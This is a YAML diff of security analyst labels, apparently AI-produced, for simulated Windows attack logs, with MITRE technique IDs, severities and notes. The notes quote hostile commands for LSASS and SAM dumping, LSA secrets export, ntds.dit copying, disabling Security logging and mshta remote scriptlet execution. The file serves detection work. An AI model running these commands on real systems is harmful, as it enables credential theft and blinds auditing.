+  SDWIN-200921230246/workstation6/1:
+    fingerprint: c093314bf612
+    verdict: malicious
+    techniques:
+    - T1550.002
+    - T1134.001
+    key_events:
+    - SDWIN-200921230246:641
+    - SDWIN-200921230246:953
+    severity: critical
+    notes: 'ws6: Rubeus asktgt with an RC4 hash and /createnetonly, opening winlogon and registering a logon process:
+      overpass-the-hash into a new logon session.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200922042230/workstation5/1:
+    fingerprint: d6a213f4ebec
+    verdict: malicious
+    techniques:
+    - T1003.002
+    key_events:
+    - SDWIN-200922042230:707
+    - SDWIN-200922042230:712
+    severity: critical
+    notes: 'ws5: PowerShell reads the LSA JD/Skew1/GBG SysKey parts and compiles C# on the fly: Empire PowerDump
+      SAM hash extraction.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201009173318/mordordc/1:
+    fingerprint: 1b8efca864c1
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-201009173318:4995
+    - SDWIN-201009173318:2107
+    severity: informational
+    notes: 'DC: WmiPrvSE PowerShell housekeeping and CollectGuestLogs (Azure guest agent): environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201009173318/workstation5/1:
+    fingerprint: 95fa18b0c910
+    verdict: malicious
+    techniques:
+    - T1047
+    key_events:
+    - SDWIN-201009173318:543
+    severity: medium
+    notes: 'ws5: wmic /node:WORKSTATION6 os get: remote WMI call that triggers the wbemcomn.dll hijack on ws6.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201009173318/workstation6/1:
+    fingerprint: 6a609ac51614
+    verdict: malicious
+    techniques:
+    - T1574.001
+    - T1021.002
+    - T1047
+    key_events:
+    - SDWIN-201009173318:446
+    - SDWIN-201009173318:652
+    - SDWIN-201009173318:1030
+    severity: critical
+    notes: 'ws6: wbemcomn.dll written into System32\wbem over the admin share, loaded by WmiPrvSE after remote WMI
+      from ws5; notepad then makes network connections (injected implant).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201009183000/mordordc/1:
+    fingerprint: f931a65bcedc
+    verdict: unsure
+    techniques: []
+    key_events:
+    - SDWIN-201009183000:5645
+    severity: low
+    notes: 'DC: only SAM password-policy enumeration; nothing identifies the caller.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201009183000/workstation5/1:
+    fingerprint: dda6a5f3e2b5
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-201009183000:9474
+    - SDWIN-201009183000:5120
+    severity: informational
+    notes: 'ws5: Explorer updating RunMRU, svchost updating AuthRoot certificates, RuntimeBroker Edge backup, BGInfo
+      registry: normal desktop/OS activity. The attack''s ws5 side raised no alert here.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201009183000/workstation6/1:
+    fingerprint: 8e40c2cba0d7
+    verdict: malicious
+    techniques:
+    - T1574.001
+    - T1021.003
+    - T1021.002
+    key_events:
+    - SDWIN-201009183000:12873
+    - SDWIN-201009183000:12890
+    - SDWIN-201009183000:21265
+    severity: critical
+    notes: 'ws6: iertutil.dll planted in Program Files\Internet Explorer over C$ from ws5, loaded by iexplore.exe
+      started via DCOM; notepad then talks to the network: DCOM IE DLL hijack.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201012183248/workstation5/1:
+    fingerprint: 0c1fca5cb0ad
+    verdict: malicious
+    techniques:
+    - T1218
+    - T1055
+    key_events:
+    - SDWIN-201012183248:594
+    - SDWIN-201012183248:860
+    severity: high
+    notes: 'ws5: wuauclt.exe /UpdateDeploymentProvider C:\ProgramData\SimpleInjection.dll /RunHandlerComServer loads
+      an attacker DLL; notepad then makes network connections (injection).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201017061100/workstation5/1:
+    fingerprint: b3f60a30e652
+    verdict: malicious
+    techniques:
+    - T1220
+    - T1057
+    key_events:
+    - SDWIN-201017061100:189
+    severity: high
+    notes: 'ws5: wmic process list /FORMAT:<remote .xsl>: XSL script execution (SquiblyTwo) fetched from GitHub;
+      spawns calc.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201018195009/workstation5/1:
+    fingerprint: 53f5325cf71a
+    verdict: malicious
+    techniques:
+    - T1003.001
+    key_events:
+    - SDWIN-201018195009:17
+    - SDWIN-201018195009:75
+    - SDWIN-201018195009:76
+    severity: critical
+    notes: 'ws5: rundll32 comsvcs.dll MiniDump <lsass pid> ...lsass-comsvcs.dmp full: LSASS memory dump.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201018225619/workstation5/1:
+    fingerprint: b6a4c75772ee
+    verdict: malicious
+    techniques:
+    - T1003.001
+    key_events:
+    - SDWIN-201018225619:20
+    - SDWIN-201018225619:52
+    severity: critical
+    notes: 'ws5: Outflank-Dumpert.exe opens lsass and writes C:\Windows\Temp\dumpert.dmp: LSASS dump via direct
+      syscalls.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201019002900/workstation5/1:
+    fingerprint: d1bd31212b83
+    verdict: malicious
+    techniques:
+    - T1003.002
+    - T1006
+    key_events:
+    - SDWIN-201019002900:890
+    severity: critical
+    notes: 'ws5: esentutl /y /vss copies config\SAM to ProgramData through a volume shadow copy: SAM theft.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201019033054/workstation5/1:
+    fingerprint: 4c6cf6a65350
+    verdict: malicious
+    techniques:
+    - T1003.004
+    - T1569.002
+    key_events:
+    - SDWIN-201019033054:4
+    - SDWIN-201019033054:203
+    severity: critical
+    notes: 'ws5: PsExec -s runs reg save HKLM\security\policy\secrets as SYSTEM via PSEXESVC: LSA secrets dump.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201019224718/workstation5/1:
+    fingerprint: c726c2a78add
+    verdict: malicious
+    techniques:
+    - T1037.001
+    key_events:
+    - SDWIN-201019224718:10
+    - SDWIN-201019224718:98
+    severity: high
+    notes: 'ws5: HKCU\Environment UserInitMprLogonScript set to a .bat in Temp: logon-script persistence.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201019232515/workstation5/1:
+    fingerprint: 0f69cbaa511f
+    verdict: malicious
+    techniques:
+    - T1218.013
+    - T1055.001
+    key_events:
+    - SDWIN-201019232515:129
+    - SDWIN-201019232515:36
+    - SDWIN-201019232515:391
+    severity: high
+    notes: 'ws5: PowerShell drops C:\ProgramData\T1055.dll and mavinject.exe /INJECTRUNNING injects it into notepad
+      (remote thread): DLL injection through a signed Windows binary.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201021001911/workstation5/1:
+    fingerprint: 88921598815b
+    verdict: malicious
+    techniques:
+    - T1562.004
+    key_events:
+    - SDWIN-201021001911:1732
+    - SDWIN-201021001911:2081
+    severity: medium
+    notes: 'ws5: netsh adds an inbound allow rule for TCP 450 (''atomic testing''), later deleted: firewall modification.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201021204544/workstation5/1:
+    fingerprint: f8eb03890444
+    verdict: malicious
+    techniques:
+    - T1543.003
+    key_events:
+    - SDWIN-201021204544:2
+    - SDWIN-201021204544:127
+    - SDWIN-201021204544:13
+    severity: high
+    notes: 'ws5: sc config Fax binPath= powershell ...; services.exe then starts PowerShell: service hijack for
+      execution/persistence (path later restored).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201021232814/workstation5/1:
+    fingerprint: e4f806db7399
+    verdict: unsure
+    techniques: []
+    key_events:
+    - SDWIN-201021232814:2
+    severity: low
+    notes: 'ws5: a single reg query for the Internet Explorer svcVersion from cmd. Software discovery, but alone
+      it is indistinguishable from admin or inventory activity.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022002145/workstation5/1:
+    fingerprint: 193e39cadcf4
+    verdict: malicious
+    techniques:
+    - T1218.001
+    key_events:
+    - SDWIN-201022002145:185
+    - SDWIN-201022002145:368
+    severity: high
+    notes: 'ws5: PowerShell drops T1218.001.chm into ProgramData; hh.exe opens it and spawns cmd /c calc.exe: CHM
+      proxy execution.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022013121/workstation5/1:
+    fingerprint: 849a28ec4581
+    verdict: malicious
+    techniques:
+    - T1218.002
+    key_events:
+    - SDWIN-201022013121:24
+    - SDWIN-201022013121:34
+    - SDWIN-201022013121:407
+    severity: medium
+    notes: 'ws5: control.exe / rundll32 Control_RunDLL loads C:\ProgramData\calc.cpl (unsigned): Control Panel item
+      proxy execution.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022015432/workstation5/1:
+    fingerprint: ab2c87570ee9
+    verdict: malicious
+    techniques:
+    - T1218.003
+    - T1548.002
+    key_events:
+    - SDWIN-201022015432:181
+    - SDWIN-201022015432:648
+    - SDWIN-201022015432:655
+    severity: high
+    notes: 'ws5: cmstp.exe /s /au with a UAC-bypass .inf; DllHost (CMSTPLUA COM) writes App Paths and spawns an
+      elevated cmd, then whoami: CMSTP UAC bypass.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022022144/workstation5/1:
+    fingerprint: f4f8f25accee
+    verdict: malicious
+    techniques:
+    - T1218.005
+    key_events:
+    - SDWIN-201022022144:5
+    - SDWIN-201022022144:349
+    severity: high
+    notes: 'ws5: mshta javascript:GetObject(''script:https://raw.githubusercontent.com/...mshta.sct''): remote scriptlet
+      executed by mshta.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022025808/workstation5/1:
+    fingerprint: 7e89a48d32e8
+    verdict: malicious
+    techniques:
+    - T1218.005
+    - T1059.001
+    - T1518.001
+    key_events:
+    - SDWIN-201022025808:4
+    - SDWIN-201022025808:30
+    severity: high
+    notes: 'ws5: mshta vbscript:Execute runs PowerShell ''Get-Service sysmon'': mshta proxy execution and a check
+      for the Sysmon sensor.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022035214/workstation5/1:
+    fingerprint: ef64098446aa
+    verdict: malicious
+    techniques:
+    - T1218.005
+    - T1547.001
+    key_events:
+    - SDWIN-201022035214:438
+    - SDWIN-201022035214:201
+    - SDWIN-201022035214:207
+    severity: high
+    notes: 'ws5: PowerShell writes T1218.005.hta into the user''s Startup folder and mshta runs it, spawning cmd
+      /c calc.exe: HTA execution plus startup-folder persistence.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022042947/mordordc/1:
+    fingerprint: 75de5fdc14d4
+    verdict: malicious
+    techniques:
+    - T1558.003
+    - T1021.006
+    key_events:
+    - SDWIN-201022042947:1125
+    - SDWIN-201022042947:7414
+    severity: high
+    notes: 'DC: RC4 service-ticket requests from ws5 (Kerberoasting) and wsmprovhost spawning PowerShell (inbound
+      WinRM session).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022042947/workstation5/1:
+    fingerprint: 21dad1a03c7e
+    verdict: malicious
+    techniques:
+    - T1110.003
+    - T1558.003
+    - T1135
+    - T1021.006
+    key_events:
+    - SDWIN-201022042947:19
+    - SDWIN-201022042947:2795
+    severity: critical
+    notes: 'ws5: PurpleSharp.exe /t T1110.003,T1558.003,T1135,T1021.006 (attack simulation): LDAP/Kerberos to the
+      DC, share enumeration and WinRM sessions to ws6/ws7.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022042947/workstation6/1:
+    fingerprint: a56cc4226c3c
+    verdict: malicious
+    techniques:
+    - T1021.006
+    - T1135
+    key_events:
+    - SDWIN-201022042947:4447
+    - SDWIN-201022042947:2455
+    severity: high
+    notes: 'ws6: wsmprovhost spawns PowerShell for an inbound WinRM session from ws5; ws5 also enumerates shares
+      (NetrShareEnum).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201022042947/workstation7/1:
+    fingerprint: c618afe989de
+    verdict: malicious
+    techniques:
+    - T1021.006
+    - T1135
+    key_events:
+    - SDWIN-201022042947:4352
+    - SDWIN-201022042947:1302
+    severity: high
+    notes: 'ws7: wsmprovhost spawns PowerShell for an inbound WinRM session from ws5; ws5 also enumerates shares
+      (NetrShareEnum).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201023020513/workstation5/1:
+    fingerprint: bdc231c6c927
+    verdict: malicious
+    techniques:
+    - T1218
+    key_events:
+    - SDWIN-201023020513:197
+    - SDWIN-201023020513:20
+    severity: medium
+    notes: 'ws5: PowerShell drops T1218-2.dll and Register-CimProvider.exe -Path loads it (spawns calc): signed-binary
+      proxy execution.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201023023651/workstation5/1:
+    fingerprint: d99b7d89d791
+    verdict: malicious
+    techniques:
+    - T1197
+    - T1105
+    key_events:
+    - SDWIN-201023023651:3
+    severity: medium
+    notes: 'ws5: bitsadmin /transfer downloads a file from raw.githubusercontent.com: BITS used as a downloader.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201023031210/workstation5/1:
+    fingerprint: 21607391b0c9
+    verdict: malicious
+    techniques:
+    - T1055.002
+    key_events:
+    - SDWIN-201023031210:6
+    - SDWIN-201023031210:239
+    - SDWIN-201023031210:380
+    severity: high
+    notes: 'ws5: PurpleSharp.exe /t T1055.002 opens notepad and creates a remote thread; notepad then runs ping:
+      PE injection.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201026235835/workstation5/1:
+    fingerprint: 53a0965d90ed
+    verdict: malicious
+    techniques:
+    - T1055
+    key_events:
+    - SDWIN-201026235835:2
+    severity: high
+    notes: 'ws5: ProcessHerpaderping.exe mimikatz.exe wardog.exe SnippingTool.exe: runs Mimikatz under a disguised
+      image (process herpaderping).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201029001615/workstation5/1:
+    fingerprint: 1380ef9aa52b
+    verdict: unsure
+    techniques: []
+    key_events:
+    - SDWIN-201029001615:1661
+    severity: low
+    notes: 'ws5: PowerShell adds an inbound firewall allow rule for python.exe in the user''s AppData. Could be
+      someone hosting files, could be a developer: nothing else is shown.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201029202324/workstation5/1:
+    fingerprint: e543d2599baa
+    verdict: malicious
+    techniques:
+    - T1069.002
+    - T1087.002
+    key_events:
+    - SDWIN-201029202324:2
+    - SDWIN-201029202324:185
+    severity: medium
+    notes: 'ws5: SharpView.exe Get-ObjectAcl -SamAccountName ''Domain Admins'': AD permission/group reconnaissance.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201102163918/workstation5/1:
+    fingerprint: 2830ea006bb8
+    verdict: malicious
+    techniques:
+    - T1082
+    - T1012
+    key_events:
+    - SDWIN-201102163918:6
+    severity: medium
+    notes: 'ws5: Seatbelt.exe -group=user: host and user-configuration reconnaissance tool.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201219070027/workstation5/1:
+    fingerprint: 129305fc254a
+    verdict: malicious
+    techniques:
+    - T1053.005
+    - T1036.004
+    key_events:
+    - SDWIN-201219070027:66
+    severity: high
+    notes: 'ws5: schtasks /create /tn \Microsoft\Windows\SoftwareProtectionPlatform\EventCacheManager running cmd/notepad,
+      plus SchRpcRegisterTask to ws6 on the wire: remote scheduled task disguised as a Windows task. The MonitoringHost
+      cscript alert is SCOM noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201219070027/workstation6/1:
+    fingerprint: 6b32c7713fe5
+    verdict: malicious
+    techniques:
+    - T1053.005
+    key_events: []
+    severity: low
+    notes: 'ws6: the only alert is SCOM MonitoringHost running cscript (noise), but Zeek shows ws5 calling SchRpcRegisterTask
+      on ws6: a remote scheduled task was created. Evidence is network-only.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201219075059/workstation5/1:
+    fingerprint: 4de6a0ba3683
+    verdict: malicious
+    techniques:
+    - T1053.005
+    key_events: []
+    severity: low
+    notes: 'ws5: the only alert is SCOM MonitoringHost running cscript (noise), but Zeek shows ws5 querying and
+      changing scheduled tasks on ws6 over ITaskSchedulerService. Evidence is network-only.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-201219075059/workstation6/1:
+    fingerprint: 69855bc43b01
+    verdict: malicious
+    techniques:
+    - T1053.005
+    key_events: []
+    severity: low
+    notes: 'ws6: the only alert is SCOM MonitoringHost running cscript (noise), but Zeek shows inbound ITaskSchedulerService
+      calls from ws5 changing a task. Evidence is network-only.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-210314014019/mxs01/1:
+    fingerprint: 4a60da06e721
+    verdict: malicious
+    techniques:
+    - T1190
+    - T1505.003
+    - T1033
+    key_events:
+    - SDWIN-210314014019:4050
+    severity: critical
+    notes: 'mxs01 (Exchange): IIS worker w3wp.exe spawns cmd /c whoami: server-side code execution (ProxyLogon)
+      through the web server.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-210611210814/workstation5/1:
+    fingerprint: 41a9948d7655
+    verdict: malicious
+    techniques:
+    - T1134.001
+    - T1543.003
+    - T1105
+    key_events:
+    - SDWIN-210611210814:1726
+    - SDWIN-210611210814:1759
+    - SDWIN-210611210814:2501
+    - SDWIN-210611210814:2089
+    severity: critical
+    notes: 'ws5: sc create tbbd05 with binpath ''cmd echo ... > \\.\pipe\...'', then the service is started and
+      stopped: Cobalt Strike-style getsystem named-pipe impersonation; Cobalt Strike named pipes; curl beaconing
+      to an IP (APT Simulator).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-220630130349/pedro-computer/1:
+    fingerprint: be4a373b2d32
+    verdict: malicious
+    techniques:
+    - T1562.002
+    key_events:
+    - SDWIN-220630130349:117
+    - SDWIN-220630130349:218
+    - SDWIN-220630130349:12748
+    - SDWIN-220630130349:147
+    severity: high
+    notes: 'pedro-computer: payload.exe runs auditpol to disable DS Access / Account Logon auditing and then auditpol
+      /clear: audit policy tampering.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-220705170038/desktop-cqf82l6/1:
+    fingerprint: 19271b6cbe8f
+    verdict: malicious
+    techniques:
+    - T1562.002
+    key_events:
+    - SDWIN-220705170038:19608
+    - SDWIN-220705170038:19630
+    - SDWIN-220705170038:19638
+    severity: high
+    notes: 'desktop-cqf82l6: wevtutil set-log Security /logfilename to Not-Important-Log.evtx; EventLog Security\File
+      value changed: Security log redirected.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-220708104215/pedro01/1:
+    fingerprint: 5ecb4556bfea
+    verdict: malicious
+    techniques:
+    - T1059.001
+    key_events:
+    - SDWIN-220708104215:11875
+    - SDWIN-220708104215:13992
+    severity: high
+    notes: 'pedro01: Downloads\payload.exe hosts the PowerShell engine (unmanaged PowerShell) and loads attack functions
+      such as Invoke-DcSync: C2 agent with a post-exploitation module.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-220708104300/pedro01/1:
+    fingerprint: d2594acfdd32
+    verdict: unsure
+    techniques: []
+    key_events:
+    - SDWIN-220708104300:6555
+    severity: low
+    notes: 'pedro01: cmd starts a bare ''powershell''. Probably the operator''s shell, but nothing in the event
+      shows what it did.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-220708104300/pedro01/2:
+    fingerprint: d4e4c6eae3f6
+    verdict: malicious
+    techniques:
+    - T1059.001
+    key_events:
+    - SDWIN-220708104300:26577
+    - SDWIN-220708104300:30962
+    severity: high
+    notes: 'pedro01: payload.exe hosts the PowerShell engine and loads attack functions (Invoke-DcSync etc.): C2
+      agent running unmanaged PowerShell.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-220708104300/pedro01/3:
+    fingerprint: fb338f06f834
+    verdict: unsure
+    techniques: []
+    key_events:
+    - SDWIN-220708104300:331
+    severity: low
+    notes: 'pedro01: cmd starts a bare ''powershell''. Nothing in the event shows what it did.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-220803205800/pedro01/1:
+    fingerprint: ae98ac0cad0f
+    verdict: malicious
+    techniques:
+    - T1562.002
+    - T1112
+    - T1059.001
+    key_events:
+    - SDWIN-220803205800:29142
+    - SDWIN-220803205800:30009
+    severity: high
+    notes: 'pedro01: payload.exe creates HKLM\...\Control\MiniNt (makes Windows treat itself as WinPE, which stops
+      Security event logging) and runs unmanaged PowerShell with attack functions.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-220803205800/pedro01/2:
+    fingerprint: 462a756e0599
+    verdict: malicious
+    techniques:
+    - T1562.002
+    - T1112
+    key_events:
+    - SDWIN-220803205800:20543
+    - SDWIN-220803205800:20556
+    severity: high
+    notes: 'pedro01: REG ADD HKLM\SYSTEM\CurrentControlSet\Control\MiniNt: disables Security event logging.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-230718151900/dc01/1:
+    fingerprint: 62e8b35c0a38
+    verdict: malicious
+    techniques:
+    - T1003.003
+    key_events:
+    - SDWIN-230718151900:179
+    - SDWIN-230718151900:7792
+    severity: critical
+    notes: 'dc01: ntdsutil "ac i ntds" "ifm" "create full C:\Windows\Temp\ntds_T1003" writes a copy of ntds.dit:
+      AD database theft. Password-policy and file-shredding alerts are noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-230720004300/dc01/1:
+    fingerprint: fcf5e7eb0c6c
+    verdict: malicious
+    techniques:
+    - T1059.001
+    - T1562.001
+    - T1069.002
+    key_events:
+    - SDWIN-230720004300:76
+    - SDWIN-230720004300:12810
+    - SDWIN-230720004300:48
+    severity: critical
+    notes: 'dc01: Empire PowerShell launcher (-noP -sta -w 1 -enc) with AMSI bypass runs on the domain controller,
+      and privileged AD groups are queried. The NinjaCopy ntds.dit read itself raised no alert.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
